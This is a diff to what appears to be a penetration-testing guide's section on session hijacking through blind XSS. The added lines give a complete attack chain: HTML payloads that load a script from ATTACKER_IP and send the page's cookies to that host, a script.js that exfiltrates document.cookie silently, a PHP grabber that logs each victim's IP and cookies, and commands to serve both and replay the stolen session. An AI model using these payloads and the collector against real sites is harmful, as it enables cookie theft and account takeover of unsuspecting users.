@@ -75,11 +75,33 @@ Catch the credentials with a small PHP page that logs `username`/`password` then
 **Session hijacking / blind XSS** — exfiltrate the cookie to your server. When the vulnerable page is one you cannot see (a support ticket, an admin-only field = *blind* XSS), load a remote script named after the field so the callback tells you which input fired:
 
 ```html
-<script src=http://ATTACKER_IP/username></script>
-<img src=x onerror="new Image().src='http://ATTACKER_IP/?c='+document.cookie">
+<script src=http://ATTACKER_IP/script.js></script>
+<img src=x onerror="new Image().src='http://ATTACKER_IP/index.php?c='+document.cookie">
 ```
 
-A PHP grabber splits and logs the cookies; set the stolen value in the browser's storage (Shift+F9 in Firefox) and reload to ride the victim's session.
+Two files on your box do the catching. `script.js` reads the cookie and sends it as a query string — `new Image()` fires the request silently, no redirect or visible fetch:
+
+```javascript
+new Image().src='http://ATTACKER_IP/index.php?c='+document.cookie;
+```
+
+`index.php` splits the `;`-separated pairs, URL-decodes each and logs it with the victim's IP:
+
+```php
+<?php
+if (isset($_GET['c'])) {
+    $list = explode(";", $_GET['c']);
+    foreach ($list as $value) {
+        $cookie = urldecode($value);
+        $file = fopen("cookies.txt", "a+");
+        fputs($file, "Victim IP: {$_SERVER['REMOTE_ADDR']} | Cookie: {$cookie}\n");
+        fclose($file);
+    }
+}
+?>
+```
+
+Serve both with `php -S 0.0.0.0:80` (or `python3 -m http.server` for a plain file-request log), inject the `<script src>` so the victim's browser loads `script.js`, then watch `cookies.txt` fill. Set the stolen value in the browser's storage (Shift+F9 in Firefox) and reload to ride the victim's session.
 
 ## Notes
 
